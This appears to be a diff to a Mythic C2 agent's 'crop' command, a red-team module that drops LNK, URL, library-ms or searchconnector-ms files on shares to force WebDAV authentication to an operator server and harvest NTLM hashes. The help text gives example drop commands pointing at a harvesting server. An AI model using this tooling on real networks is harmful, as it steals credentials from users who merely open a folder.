@@ -1,114 +1,140 @@
 from mythic_container.MythicRPC import *
 from mythic_container.MythicCommandBase import *
 
-class FarmerArguments(TaskArguments):
+from .athena_utils.cli_parser import parse_cli_arguments
+
+
+class CropArguments(TaskArguments):
     def __init__(self, command_line, **kwargs):
         super().__init__(command_line, **kwargs)
         self.args = [
             CommandParameter(
                 name="targetLocation",
                 type=ParameterType.String,
-                description="The location to drop the file",
-                parameter_group_info=[ParameterGroupInfo(
+                description="The location to drop or clean the file",
+                parameter_group_info=[
+                    ParameterGroupInfo(
                         required=True,
                         ui_position=0,
-                        group_name="Default"
+                        group_name="Create",
+                    ),
+                    ParameterGroupInfo(
+                        required=True,
+                        ui_position=0,
+                        group_name="Clean",
                     ),
                 ],
-                
             ),
             CommandParameter(
                 name="targetFilename",
                 type=ParameterType.String,
-                description="The filename",
-                parameter_group_info=[ParameterGroupInfo(
+                description="The filename (.lnk, .url, .library-ms, .searchconnector-ms)",
+                parameter_group_info=[
+                    ParameterGroupInfo(
                         required=True,
                         ui_position=1,
-                        group_name="Default"
+                        group_name="Create",
+                    ),
+                    ParameterGroupInfo(
+                        required=True,
+                        ui_position=1,
+                        group_name="Clean",
                     ),
                 ],
-                
             ),
             CommandParameter(
                 name="targetPath",
                 type=ParameterType.String,
-                description="Webdav path location",
-                parameter_group_info=[ParameterGroupInfo(
+                description="WebDAV path location",
+                parameter_group_info=[
+                    ParameterGroupInfo(
                         required=True,
                         ui_position=2,
-                        group_name="Default"
+                        group_name="Create",
                     ),
                 ],
-                
             ),
             CommandParameter(
                 name="targetIcon",
                 type=ParameterType.String,
                 description="LNK Icon location",
-                default_value = "",
-                parameter_group_info=[ParameterGroupInfo(
+                default_value="",
+                parameter_group_info=[
+                    ParameterGroupInfo(
                         required=False,
                         ui_position=3,
-                        group_name="Default"
+                        group_name="Create",
                     ),
                 ],
             ),
             CommandParameter(
                 name="recurse",
                 type=ParameterType.Boolean,
-                default_value = False,
+                default_value=False,
                 description="Write the file to every sub folder of the specified path",
-                parameter_group_info=[ParameterGroupInfo(
+                parameter_group_info=[
+                    ParameterGroupInfo(
                         required=False,
                         ui_position=4,
-                        group_name="Default"
+                        group_name="Create",
                     ),
                 ],
             ),
             CommandParameter(
                 name="clean",
                 type=ParameterType.Boolean,
-                default_value = False,
+                default_value=True,
                 description="Remove the file from every sub folder of the specified path",
-                parameter_group_info=[ParameterGroupInfo(
+                parameter_group_info=[
+                    ParameterGroupInfo(
                         required=False,
-                        ui_position=5,
-                        group_name="Default"
+                        ui_position=2,
+                        group_name="Clean",
                     ),
                 ],
-            )
+            ),
         ]
 
-    async def parse_arguments(self):
-        if len(self.command_line) > 0:
-            if self.command_line[0] == "{":
-                self.load_args_from_json_string(self.command_line)
-            else:
-                self.add_arg("port", self.command_line.split()[0])
+    def _set_parameter_group(self):
+        clean_param = next((a for a in self.args if a.name == "clean"), None)
+        if clean_param is not None and clean_param.user_supplied:
+            self.parameter_group_name = "Clean" if bool(self.get_arg("clean")) else "Create"
+        elif self.parameter_group_name == "Clean":
+            self.parameter_group_name = "Clean"
         else:
-            raise ValueError("Missing arguments")
+            self.parameter_group_name = "Create"
+
+    async def parse_arguments(self):
+        parse_cli_arguments(self, require_args=True, usage=CropCommand.help_cmd)
+        self._set_parameter_group()
+
+    async def parse_dictionary(self, dictionary_arguments):
+        self.load_args_from_dictionary(dictionary_arguments)
+        self._set_parameter_group()
 
 
-class FarmerCommand(CommandBase):
+class CropCommand(CommandBase):
     cmd = "crop"
     needs_admin = False
-    help_cmd = "crop"
-    description = "Drop a file for hash collection"
+    description = "Drop or clean a file for hash collection"
     version = 1
     help_cmd = """Crop https://github.com/mdsecactivebreach/Farmer
     created by @domchell
 
 Crop is a tool that can create LNK files that initiate a WebDAV connection when browsing to a folder where it's stored.
 
-Supported LNK types: .lnk, .url, .library-ms, .searchconnect-ms
+Supported LNK types: .lnk, .url, .library-ms, .searchconnector-ms
 
 Drop an LNK file
 crop -targetLocation \\\\myserver\\shared\\ -targetFilename Athena.lnk -targetPath \\\\MyCropServer:8080\\harvest -targetIcon \\\\MyCropServer:8080\\harvest\\my.ico
 
-Drop a .searchconnect-ms
-crop -targetLocation \\\\myserver\\shared\\ -targetFilename Athena.searchconnector-ms -targetPath \\MyCropServer:8080\\harvest -recurse """
+Drop a .searchconnector-ms
+crop -targetLocation \\\\myserver\\shared\\ -targetFilename Athena.searchconnector-ms -targetPath \\\\MyCropServer:8080\\harvest -recurse
+
+Clean dropped files
+crop -targetLocation \\\\myserver\\shared\\ -targetFilename Athena.lnk -clean"""
     author = "@domchell, @checkymander"
-    argument_class = FarmerArguments
+    argument_class = CropArguments
     browser_script = BrowserScript(script_name="crop", author="@checkymander")
     attackmapping = ["T1187"]
     attributes = CommandAttributes(
@@ -116,11 +142,27 @@ crop -targetLocation \\\\myserver\\shared\\ -targetFilename Athena.searchconnect
     )
 
     async def create_go_tasking(self, taskData: PTTaskMessageAllData) -> PTTaskCreateTaskingMessageResponse:
-        response = PTTaskCreateTaskingMessageResponse(
+        group_name = taskData.args.get_parameter_group_name()
+        location = taskData.args.get_arg("targetLocation")
+        filename = taskData.args.get_arg("targetFilename")
+
+        if group_name == "Clean":
+            taskData.args.add_arg(
+                "clean",
+                True,
+                type=ParameterType.Boolean,
+                parameter_group_info=[ParameterGroupInfo(group_name="Clean", required=False, ui_position=2)],
+            )
+            display = f"clean {filename} in {location}"
+        else:
+            target_path = taskData.args.get_arg("targetPath")
+            display = f"create {filename} in {location} -> {target_path}"
+
+        return PTTaskCreateTaskingMessageResponse(
             TaskID=taskData.Task.ID,
             Success=True,
+            DisplayParams=display,
         )
-        return response
 
     async def process_response(self, task: PTTaskMessageAllData, response: any) -> PTTaskProcessResponseMessageResponse:
         pass
